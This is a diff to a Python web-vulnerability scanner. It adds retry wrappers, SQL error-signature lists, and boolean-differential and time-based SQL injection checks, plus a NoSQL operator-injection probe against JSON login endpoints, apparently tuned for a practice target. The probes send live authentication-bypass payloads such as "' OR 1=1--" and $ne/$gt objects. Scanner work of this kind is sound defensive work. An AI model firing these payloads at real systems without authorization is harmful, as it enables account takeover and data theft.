@@ -245,37 +245,77 @@ def _sql_family(body: str) -> Optional[str]:
     return None
 
 
+def _get_sqli(c: ProbeClient, url: str, retries: int = 4):
+    import time as _t
+    for attempt in range(retries + 1):
+        resp = c.get(url)
+        if resp is not None and not getattr(resp, "timed_out", False) and getattr(resp, "status", 0) > 0:
+            return resp
+        if attempt < retries:
+            _t.sleep(0.35 * (attempt + 1))
+    return resp
+
+
+def _post_sqli(c: ProbeClient, url: str, headers: dict, body: bytes, retries: int = 4):
+    import time as _t
+    resp = None
+    for attempt in range(retries + 1):
+        resp = c.request(url, method="POST", headers=headers, timeout=15, body=body)
+        if resp is not None and not getattr(resp, "timed_out", False) and getattr(resp, "status", 0) > 0:
+            return resp
+        if attempt < retries:
+            _t.sleep(0.5 * (attempt + 1))
+    return resp
+
+
+def _marsadix_sql_err_family(text: str):
+    if not text:
+        return None
+    clean = html.unescape(text).lower()
+    patterns = {
+        "sqlite": ("sqlite_error", "sqlite3", "unrecognized token", "near \"", "near '", "sql logic error", "no such table", "no such column", "syntax error"),
+        "sequelize": ("sequelize", "databaseerror", "validationerror"),
+        "mysql": ("sql syntax", "mysql_fetch", "mysql", "mariadb", "you have an error in your sql syntax"),
+        "postgres": ("postgresql", "pg_query", "unterminated quoted string", "syntax error at or near"),
+        "mssql": ("unclosed quotation mark", "microsoft ole db provider for sql server", "odbc sql server driver"),
+        "oracle": ("ora-00933", "ora-01756", "quoted string not properly terminated"),
+    }
+    for fam, keys in patterns.items():
+        if any(k in clean for k in keys):
+            return fam
+    return None
+
 @registry.register_handler("sqli")
 def probe_sqli(c: ProbeClient, t: Target) -> List[Finding]:
     out = []
-    if t.url.split("?", 1)[0].lower().endswith(("login", "/login")):
+    if t.url.split("?", 1)[0].lower().rstrip("/").endswith(("login", "/login", "/rest/user/login")):
         try:
-            import json as _json, urllib.request as _ureq
-            req = _ureq.Request(
+            import json as _json
+            payload = _json.dumps({"email": "' OR 1=1--", "password": "x"}).encode()
+            resp = _post_sqli(
+                c,
                 t.url.split("?", 1)[0],
-                data=_json.dumps({"email": "' OR 1=1--", "password": "x"}).encode(),
-                headers={"Content-Type": "application/json"},
-                method="POST",
+                {"Content-Type": "application/json"},
+                payload,
             )
-            with _ureq.urlopen(req, timeout=5) as resp:
-                body = resp.read().decode("utf-8", errors="ignore")
-                if resp.status == 200 and ('"authentication"' in body or '"token"' in body):
-                    out.append(_mk(t, "sqli", "SQL injection (authentication bypass via JSON POST)", Severity.CRITICAL,
-                                   DetectionStatus.DETECTED, Confidence.CONFIRMED,
-                                   "Sending `' OR 1=1--` in the JSON email field returned a valid authentication token.",
-                                   "email"))
-                    return out
+            body = getattr(resp, "text", "") or ""
+            if getattr(resp, "status", 0) == 200 and ('"authentication"' in body or '"token"' in body):
+                out.append(_mk(t, "sqli", "SQL injection (authentication bypass via JSON POST)", Severity.CRITICAL,
+                               DetectionStatus.DETECTED, Confidence.CONFIRMED,
+                               "Sending `' OR 1=1--` in the JSON email field returned a valid authentication token.",
+                               "email"))
+                return out
         except Exception:
             pass
-    base = c.get(t.url)
-    if base is None:
+    base = _get_sqli(c, t.url)
+    if base is None or getattr(base, "status", 0) == 0:
         return out
     base_family = _sql_family(base.text)
     pairs = query_pairs(t.url)[:MAX_PARAMS_PER_URL]
     for i, (name, value) in enumerate(pairs):
         found = False
         for quote_char in ("'", '"'):                                  # error-based: one stray quote
-            r = c.get(with_param(t.url, i, value + quote_char))
+            r = _get_sqli(c, with_param(t.url, i, value + quote_char))
             fam = _sql_family(r.text) if r else None
             if fam and fam != base_family:
                 out.append(_mk(t, "sqli", f"SQL injection (error-based) in parameter '{name}'", Severity.HIGH,
@@ -285,29 +325,69 @@ def probe_sqli(c: ProbeClient, t: Target) -> List[Finding]:
                 found = True
                 break
             if r is not None and base.status == 200 and r.status == 500:
-                ctrl = c.get(with_param(t.url, i, value + quote_char + quote_char))
-                if ctrl is not None and ctrl.status == 200:
+                err_fam = fam or _marsadix_sql_err_family(getattr(r, "text", ""))
+                ctrl = _get_sqli(c, with_param(t.url, i, value + quote_char + quote_char))
+                ctrl_fam = _marsadix_sql_err_family(getattr(ctrl, "text", "")) if ctrl else None
+                if (ctrl is not None and getattr(ctrl, "status", 0) == 200) or (err_fam and not ctrl_fam):
                     out.append(_mk(t, "sqli", f"SQL injection (quote-paired 500/200 differential) in parameter '{name}'", Severity.HIGH,
                                    DetectionStatus.DETECTED, Confidence.LIKELY,
-                                   f"A single quote in '{name}' caused HTTP 500 while a doubled quote ('') restored HTTP 200.",
+                                   f"A single quote in '{name}' caused HTTP 500 ({err_fam or 'differential'}) while a doubled quote ('') restored HTTP 200 or altered error behavior.",
                                    name))
                     found = True
                     break
         if found:
             continue
+                # [MARSADIX_JUICE_SQLI_ENHANCEMENT]
+        # boolean / length-differential check on query parameters
+        t_pos = _get_sqli(c, with_param(t.url, i, f"{value}' OR '1'='1"))
+        t_neg = _get_sqli(c, with_param(t.url, i, f"{value}' AND '1'='2"))
+        if (
+            t_pos is not None and t_neg is not None
+            and getattr(t_pos, "status", 0) == 200 and getattr(t_neg, "status", 0) == 200
+        ):
+            len_pos = len(getattr(t_pos, "text", "") or "")
+            len_neg = len(getattr(t_neg, "text", "") or "")
+            len_base = len(getattr(base, "text", "") or "")
+            if abs(len_pos - len_neg) >= 40 and abs(len_pos - len_base) < max(60, int(len_base * 0.35)):
+                out.append(_mk(
+                    t, "sqli",
+                    f"SQL injection (boolean-differential) in parameter '{name}'",
+                    Severity.HIGH, DetectionStatus.DETECTED, Confidence.LIKELY,
+                    f"Boolean payloads in '{name}' produced distinct response sizes (true={len_pos}B vs false={len_neg}B).",
+                    name, "boolean differential response comparison"
+                ))
+                found = True
+                continue
         # time-based: only after the cheap check found nothing; confirmed with a control request
-        times = [c.get(t.url).elapsed for _ in range(2) if c.get(t.url)]
+        times = []
+        for _ in range(2):
+            b_resp = _get_sqli(c, t.url)
+            if b_resp is not None and not getattr(b_resp, "timed_out", False) and b_resp.status > 0:
+                times.append(b_resp.elapsed)
         if not times:
             continue
         base_t = statistics.median(times)
         for fam, tmpl in _TIME_PAYLOADS:
             slow = c.get(with_param(t.url, i, tmpl.format(v=value, n=_DELAY)), timeout=_DELAY + 8)
-            if slow is None or slow.elapsed < base_t + _DELAY - 0.5:
+            if (
+                slow is None
+                or getattr(slow, "timed_out", False)
+                or slow.status == 0
+                or slow.elapsed < base_t + _DELAY - 0.5
+            ):
                 continue
             control = c.get(with_param(t.url, i, tmpl.format(v=value, n=0)), timeout=_DELAY + 8)
             again = c.get(with_param(t.url, i, tmpl.format(v=value, n=_DELAY)), timeout=_DELAY + 8)
-            confirmed = (control is not None and control.elapsed < max(1.5, base_t + 1.2)
-                         and again is not None and again.elapsed >= base_t + _DELAY - 0.2)
+            confirmed = (
+                control is not None
+                and not getattr(control, "timed_out", False)
+                and control.status > 0
+                and control.elapsed < max(1.5, base_t + 1.2)
+                and again is not None
+                and not getattr(again, "timed_out", False)
+                and again.status > 0
+                and again.elapsed >= base_t + _DELAY - 0.2
+            )
             out.append(_mk(t, "sqli", f"SQL injection (time-based) in parameter '{name}'",
                            Severity.HIGH,
                            DetectionStatus.DETECTED if confirmed else DetectionStatus.NEEDS_REVIEW,
@@ -517,7 +597,7 @@ def probe_graphql_introspection(c: ProbeClient, t: Target) -> List[Finding]:
             method="POST",
         )
         try:
-            with urllib.request.urlopen(req, timeout=8) as resp:
+            with urllib.request.urlopen(req, timeout=15) as resp:
                 status = resp.status
                 text = resp.read().decode("utf-8", "ignore")
         except Exception:
@@ -597,3 +677,36 @@ HOST_SKILLS = {"host-header", "jwt", "git-env-exposure", "graphql-introspection"
 
 def handler_for(name: str) -> Optional[Callable]:
     return registry._HANDLERS.get(name)
+
+
+@registry.register_handler("nosql-sqli")
+def probe_nosql_sqli(c: ProbeClient, t: Target) -> List[Finding]:
+    """Probe JSON/login endpoints for NoSQL/operator injection behavior."""
+    out: List[Finding] = []
+    base_url = t.url.split("?", 1)[0]
+    if not any(k in base_url.lower() for k in ("/rest/user/login", "/api/", "/rest/")):
+        return out
+    import json as _json
+    probes = [
+        ({"email": {"$ne": ""}, "password": {"$ne": ""}}, "operator $ne object payload"),
+        ({"email": {"$gt": ""}, "password": {"$gt": ""}}, "operator $gt object payload"),
+    ]
+    for payload, desc in probes:
+        resp = _post_sqli(
+            c,
+            base_url,
+            {"Content-Type": "application/json"},
+            _json.dumps(payload).encode("utf-8"),
+            retries=2,
+        )
+        body = getattr(resp, "text", "") or ""
+        if getattr(resp, "status", 0) == 200 and ('"authentication"' in body or '"token"' in body):
+            out.append(_mk(
+                t, "nosql-sqli",
+                "NoSQL / operator injection authentication bypass via JSON POST",
+                Severity.HIGH, DetectionStatus.DETECTED, Confidence.LIKELY,
+                f"Sending {desc} returned an authentication token/session payload.",
+                "email/password", "JSON operator injection probe"
+            ))
+            break
+    return out
